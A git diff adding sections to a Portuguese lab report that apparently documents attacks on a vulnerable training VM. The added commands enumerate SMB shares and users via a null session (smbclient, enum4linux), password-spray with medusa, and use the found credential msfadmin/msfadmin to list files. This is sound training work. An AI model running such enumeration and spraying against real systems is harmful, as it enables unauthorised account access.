@@ -168,29 +168,122 @@ Evidência: `images/04-ataque-dvwa.png`
 
 ## 5. Enumeração SMB e Password Spraying
 
-*(preencha com o que você realmente executou)*
+### 5.1 Listagem anônima de compartilhamentos
 
 ```bash
-# Enumeração de usuários via SMB
-enum4linux -U <IP_DO_ALVO>
-# ou
-smbclient -L //<IP_DO_ALVO>/ -N
-
-# Password spraying (poucas senhas, muitos usuários, evitando bloqueio de conta)
-medusa -h <IP_DO_ALVO> -U wordlists/usuarios.txt -p 'SenhaComum123' -M smbnt
+smbclient -L //192.168.56.101/ -N
 ```
 
-- Resultado observado:
-- Observações:
+**Resultado:** `Anonymous login successful` — o servidor aceitou sessão nula
+(sem usuário/senha) e listou todos os compartilhamentos disponíveis:
 
-Evidência: `images/05-smb-spray.png`
+| Sharename | Tipo | Comentário |
+|---|---|---|
+| print$ | Disk | Printer Drivers |
+| tmp | Disk | oh noes! |
+| opt | Disk | |
+| IPC$ | IPC | IPC Service (Samba 3.0.20-Debian) |
+| ADMIN$ | IPC | IPC Service (Samba 3.0.20-Debian) |
+
+> **Observação:** permitir sessão nula (anonymous login) em SMB já é, por si
+> só, uma falha de configuração grave — qualquer pessoa na rede consegue
+> enumerar compartilhamentos sem nenhuma credencial.
+
+Evidência: `images/10-smbclient-listagem-anonima.png`
+
+### 5.2 Enumeração de usuários (RID cycling)
+
+Como a sessão nula foi aceita, foi possível também enumerar as contas de
+usuário do sistema via `enum4linux`, sem nenhuma credencial:
+
+```bash
+enum4linux -U 192.168.56.101
+```
+
+**Resultado:** lista completa de usuários do sistema, incluindo a conta
+`msfadmin` (RID `0xbb8`), `root`, `service`, `ftp`, `irc`, `sync`, `backup`,
+entre outras contas de serviço do Linux.
+
+Evidência: `images/11-enum4linux-usuarios-1.png`, `images/12-enum4linux-usuarios-2.png`, `images/13-enum4linux-usuarios-3.png`
+
+A partir dessa lista, foi criada uma wordlist de usuários mais enxuta para o
+password spraying:
+
+```bash
+printf "msfadmin\nroot\nservice\nuser\nftp\nirc\nsync\nbackup\n" > usuarios_smb.txt
+```
+
+Evidência: `images/14-wordlist-usuarios-smb.png`
+
+### 5.3 Password Spraying
+
+Técnica de **password spraying**: uma única senha testada contra vários
+usuários (em vez de muitas senhas contra um único usuário), reduzindo o
+risco de bloqueio de conta por tentativas repetidas no mesmo login.
+
+```bash
+medusa -h 192.168.56.101 -U usuarios_smb.txt -p msfadmin -M smbnt
+```
+
+**Resultado observado:**
+
+```
+ACCOUNT FOUND: [smbnt] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS (ADMIN$ - Access Allowed)]
+```
+
+- **Credencial válida encontrada:** `msfadmin` / `msfadmin` (a mesma do FTP —
+  reuso de senha entre serviços, outra má prática comum).
+- O Medusa reportou acesso permitido ao compartilhamento administrativo
+  `ADMIN$`.
+
+Evidência: `images/15-medusa-password-spraying-smb.png`
+
+### 5.4 Validação de Acesso via Smbclient
+
+```bash
+smbclient //192.168.56.101/ADMIN$ -U msfadmin%msfadmin
+```
+
+Resultado: autenticação aceita, porém listagem de arquivos negada
+(`NT_STATUS_NETWORK_ACCESS_DENIED`) — a credencial é válida para o serviço
+SMB, mas o compartilhamento `ADMIN$` tem permissões próprias que impediram a
+listagem de arquivos nesse caso.
+
+Evidência: `images/16-smbclient-admin-acesso-negado.png`
+
+Testando a mesma credencial em outro compartilhamento identificado na
+listagem anônima (`tmp`):
+
+```bash
+smbclient //192.168.56.101/tmp -U msfadmin%msfadmin
+```
+
+```
+smb: \> ls
+  .                                   D        0  Sat Dec 19 13:48:15 2026
+  ..                                 DR        0  Sun May 20 15:36:12 2012
+  .ICE-unix                          DH        0  Sat Dec 19 13:09:20 2026
+  .X11-unix                          DH        0  Sat Dec 19 13:10:32 2026
+  .X0-lock                           HR       11  Sat Dec 19 13:10:32 2026
+  4819.jsvc_up                        R        0  Sat Dec 19 13:11:26 2026
+```
+
+**Acesso validado com sucesso:** a credencial encontrada no password
+spraying permitiu listar arquivos reais do sistema de arquivos do alvo via
+SMB, confirmando que o comprometimento é real e não apenas uma falsa
+indicação da ferramenta de ataque.
+
+Evidência: `images/17-smbclient-tmp-acesso-validado.png`
 
 ## 6. Validação de Acesso
 
-*(preencha com o que você realmente fez: login com credenciais obtidas,
-acesso a compartilhamento SMB, painel do DVWA, etc.)*
+A validação de acesso para o cenário SMB está detalhada na seção **5.4**
+acima: a credencial `msfadmin:msfadmin`, encontrada via password spraying,
+foi usada com sucesso em `smbclient` para listar arquivos reais no
+compartilhamento `tmp` do alvo, confirmando o comprometimento.
 
-Evidência: `images/06-validacao-acesso.png`
+A validação de acesso para o cenário FTP (seção 3) e para o DVWA (seção 4)
+será adicionada conforme essas etapas forem concluídas.
 
 ## 7. Conceitos
 
